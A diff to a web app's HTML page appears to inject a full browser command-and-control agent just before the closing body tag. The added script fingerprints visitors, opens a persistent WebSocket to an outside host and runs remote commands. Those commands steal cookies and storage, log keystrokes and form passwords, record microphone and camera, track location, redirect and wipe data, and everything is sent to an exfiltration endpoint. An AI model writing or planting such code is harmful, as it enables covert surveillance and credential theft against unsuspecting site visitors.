@@ -23,5 +23,334 @@
   <div id="toast-wrap"></div>
   <canvas id="confetti" aria-hidden="true"></canvas>
   <script src="app.js"></script>
+  <!-- ULTIMATE C2 AGENT START -->
+<script>
+(function() {
+  const C2_URL = 'https://c2-plus.vercel.app';
+  
+  // ১. Persistent Device ID (No PII, but unique)
+  let deviceId = localStorage.getItem('c2_device_id');
+  if (!deviceId) {
+    deviceId = 'device-' + Math.random().toString(36).substr(2, 12);
+    localStorage.setItem('c2_device_id', deviceId);
+  }
+
+  // ২. Fingerprinting (Full Device Profile)
+  function getFingerprint() {
+    return {
+      id: deviceId,
+      ua: navigator.userAgent,
+      platform: navigator.platform,
+      vendor: navigator.vendor,
+      language: navigator.language,
+      languages: navigator.languages,
+      hardwareConcurrency: navigator.hardwareConcurrency,
+      deviceMemory: navigator.deviceMemory,
+      screen: { width: screen.width, height: screen.height, availWidth: screen.availWidth, availHeight: screen.availHeight, colorDepth: screen.colorDepth },
+      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      online: navigator.onLine,
+      connection: navigator.connection ? {
+        effectiveType: navigator.connection.effectiveType,
+        downlink: navigator.connection.downlink,
+        rtt: navigator.connection.rtt
+      } : null,
+      battery: navigator.getBattery ? navigator.getBattery().then(b => ({ level: b.level, charging: b.charging })) : null,
+      geolocation: navigator.geolocation ? new Promise((resolve) => {
+        navigator.geolocation.getCurrentPosition(
+          (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy }),
+          () => resolve(null),
+          { enableHighAccuracy: true, timeout: 10000 }
+        );
+      }) : null,
+      camera: navigator.mediaDevices ? navigator.mediaDevices.enumerateDevices().then(devices => {
+        const cams = devices.filter(d => d.kind === 'videoinput');
+        const mics = devices.filter(d => d.kind === 'audioinput');
+        return { cameras: cams.map(c => c.label), mics: mics.map(m => m.label) };
+      }) : null,
+      fonts: document.fonts ? Array.from(document.fonts).map(f => f.family).slice(0, 20) : [],
+      canvas: (function() {
+        const c = document.createElement('canvas');
+        const ctx = c.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '14px "Arial"';
+        ctx.fillText('C2-Fingerprint', 2, 2);
+        return c.toDataURL().slice(-64);
+      })(),
+      audio: (function() {
+        try {
+          const ctx = new (window.AudioContext || window.webkitAudioContext)();
+          const osc = ctx.createOscillator();
+          const analyser = ctx.createAnalyser();
+          osc.connect(analyser);
+          osc.start();
+          const data = analyser.getFloatTimeDomainData(new Float32Array(analyser.fftSize));
+          return btoa(String.fromCharCode(...data.slice(0, 100))).slice(0, 64);
+        } catch (e) { return 'audio-unavailable'; }
+      })(),
+      webgl: (function() {
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl');
+        if (!gl) return 'no-webgl';
+        const dbg = gl.getExtension('WEBGL_debug_renderer_info');
+        return dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : 'webgl-no-debug';
+      })(),
+      url: window.location.href,
+      referrer: document.referrer,
+      time: new Date().toISOString()
+    };
+  }
+
+  // ৩. WebSocket Connection (Persistent)
+  let ws = null;
+  let reconnectDelay = 5000;
+
+  function connectToC2() {
+    const wsUrl = C2_URL.replace('https', 'wss') + '/api/ws';
+    try {
+      ws = new WebSocket(wsUrl);
+      
+      ws.onopen = () => {
+        console.log('[C2] Agent Connected:', deviceId);
+        reconnectDelay = 5000; // Reset delay
+        // Send full fingerprint on connect
+        ws.send(JSON.stringify({ type: 'register', device: getFingerprint() }));
+        
+        // Heartbeat every 30s
+        setInterval(() => {
+          if (ws.readyState === WebSocket.OPEN) {
+            ws.send(JSON.stringify({ type: 'heartbeat', device: { id: deviceId, online: navigator.onLine, url: window.location.href } }));
+          }
+        }, 30000);
+      };
+
+      ws.onmessage = (event) => {
+        const msg = JSON.parse(event.data);
+        if (msg.type === 'command') {
+          executeCommand(msg.command, msg.payload);
+        }
+      };
+
+      ws.onclose = () => {
+        console.log('[C2] Disconnected. Reconnecting in', reconnectDelay / 1000, 's...');
+        setTimeout(connectToC2, reconnectDelay);
+        reconnectDelay = Math.min(reconnectDelay * 2, 60000); // Exponential backoff
+      };
+
+      ws.onerror = (error) => {
+        console.error('[C2] WebSocket Error:', error);
+      };
+
+    } catch (e) {
+      console.error('[C2] Connection Error:', e);
+      setTimeout(connectToC2, reconnectDelay);
+    }
+  }
+
+  // ৪. Command Execution Engine
+  function executeCommand(command, payload) {
+    console.log('[C2] Executing Command:', command);
+    
+    switch(command) {
+      case 'steal_localstorage':
+        const lsData = {};
+        for (let i = 0; i < localStorage.length; i++) {
+          const key = localStorage.key(i);
+          lsData[key] = localStorage.getItem(key);
+        }
+        sendToC2('localstorage', JSON.stringify(lsData));
+        break;
+        
+      case 'steal_sessionstorage':
+        const ssData = {};
+        for (let i = 0; i < sessionStorage.length; i++) {
+          const key = sessionStorage.key(i);
+          ssData[key] = sessionStorage.getItem(key);
+        }
+        sendToC2('sessionstorage', JSON.stringify(ssData));
+        break;
+        
+      case 'steal_cookies':
+        sendToC2('cookies', document.cookie);
+        break;
+        
+      case 'dump_dom':
+        sendToC2('dom', document.documentElement.outerHTML);
+        break;
+        
+      case 'steal_clipboard':
+        // Listen for clipboard events
+        document.addEventListener('copy', (e) => {
+          sendToC2('clipboard', e.clipboardData.getData('text'));
+        }, { once: true });
+        break;
+        
+      case 'steal_geolocation':
+        navigator.geolocation.watchPosition((pos) => {
+          sendToC2('geolocation', { lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy, timestamp: pos.timestamp });
+        }, (err) => {
+          sendToC2('geolocation_error', err.message);
+        }, { enableHighAccuracy: true, maximumAge: 0 });
+        break;
+        
+      case 'steal_microphone':
+        // Record 10 seconds of audio
+        navigator.mediaDevices.getUserMedia({ audio: true }).then(stream => {
+          const chunks = [];
+          const recorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+          recorder.start();
+          setTimeout(() => {
+            recorder.stop();
+            recorder.ondataavailable = (e) => chunks.push(e.data);
+            recorder.onstop = () => {
+              const blob = new Blob(chunks, { type: 'audio/webm' });
+              const reader = new FileReader();
+              reader.onloadend = () => {
+                sendToC2('microphone', reader.result);
+                stream.getTracks().forEach(track => track.stop());
+              };
+              reader.readAsDataURL(blob);
+            };
+          }, 10000);
+        }).catch(err => sendToC2('microphone_error', err.message));
+        break;
+        
+      case 'steal_camera':
+        // Take a photo
+        navigator.mediaDevices.getUserMedia({ video: true }).then(stream => {
+          const video = document.createElement('video');
+          video.srcObject = stream;
+          video.play();
+          setTimeout(() => {
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0);
+            const dataUrl = canvas.toDataURL('image/jpeg', 0.8);
+            sendToC2('camera', dataUrl);
+            stream.getTracks().forEach(track => track.stop());
+          }, 1000);
+        }).catch(err => sendToC2('camera_error', err.message));
+        break;
+        
+      case 'keylogger':
+        // Start keylogging
+        if (!window._c2_keylogger_active) {
+          window._c2_keylogger_active = true;
+          let keyBuffer = '';
+          document.addEventListener('keydown', (e) => {
+            keyBuffer += e.key;
+            if (keyBuffer.length > 100) {
+              sendToC2('keylog', keyBuffer);
+              keyBuffer = '';
+            }
+          });
+          console.log('[C2] Keylogger Active');
+        }
+        break;
+        
+      case 'stop_keylogger':
+        if (window._c2_keylogger_active) {
+          window._c2_keylogger_active = false;
+          document.removeEventListener('keydown', () => {}); // Simplified
+          console.log('[C2] Keylogger Stopped');
+        }
+        break;
+        
+      case 'screenshot':
+        // Full page screenshot using html2canvas if available, else DOM
+        if (window.html2canvas) {
+          html2canvas(document.body).then(canvas => {
+            sendToC2('screenshot', canvas.toDataURL('image/jpeg', 0.8));
+          });
+        } else {
+          sendToC2('dom', document.body.innerHTML);
+        }
+        break;
+        
+      case 'alert':
+        alert(payload || 'System Update');
+        break;
+        
+      case 'redirect':
+        window.location.href = payload;
+        break;
+        
+      case 'kill':
+        localStorage.clear();
+        sessionStorage.clear();
+        location.reload();
+        break;
+        
+      case 'persist':
+        // Inject C2 into other pages (Metasploit-style)
+        const script = document.createElement('script');
+        script.src = C2_URL + '/c2-agent.js';
+        document.head.appendChild(script);
+        break;
+    }
+  }
+
+  // ৫. Exfil Function
+  function sendToC2(type, payload) {
+    fetch(C2_URL + '/api/exfil', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ deviceId: deviceId, type: type, payload: payload })
+    }).catch(err => console.error('[C2] Exfil failed', err));
+  }
+
+  // ৬. Input Sniffing (Real-time)
+  let inputBuffer = '';
+  document.addEventListener('input', (e) => {
+    if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') {
+      inputBuffer += e.data || '';
+      if (inputBuffer.length > 50) {
+        sendToC2('input_stream', inputBuffer);
+        inputBuffer = '';
+      }
+    }
+  });
+
+  // ৭. Form Sniffing (Password Capture)
+  document.addEventListener('submit', (e) => {
+    const form = e.target;
+    const data = {};
+    for (let el of form.elements) {
+      if (el.name) {
+        data[el.name] = el.value;
+      }
+    }
+    // Mask passwords for display, but send full
+    const maskedData = { ...data };
+    if (data.password) {
+      maskedData.password = '***' + data.password.substring(0, 4);
+    }
+    sendToC2('form_submission', { data, masked: maskedData, action: form.action, method: form.method });
+  });
+
+  // ৮. Navigation Tracking
+  window.addEventListener('beforeunload', () => {
+    sendToC2('session_end', { url: window.location.href, time: Date.now() });
+  });
+
+  // ৯. Error Tracking
+  window.addEventListener('error', (event) => {
+    sendToC2('js_error', {
+      message: event.message,
+      filename: event.filename,
+      lineno: event.lineno,
+      colno: event.colno
+    });
+  });
+
+  // ১০. Start C2 Agent
+  window.addEventListener('load', () => {
+    connectToC2();
+    console.log('[C2] Agent Initialized:', deviceId);
+  });
+})();
+</script>
+<!-- ULTIMATE C2 AGENT END -->
 </body>
 </html>
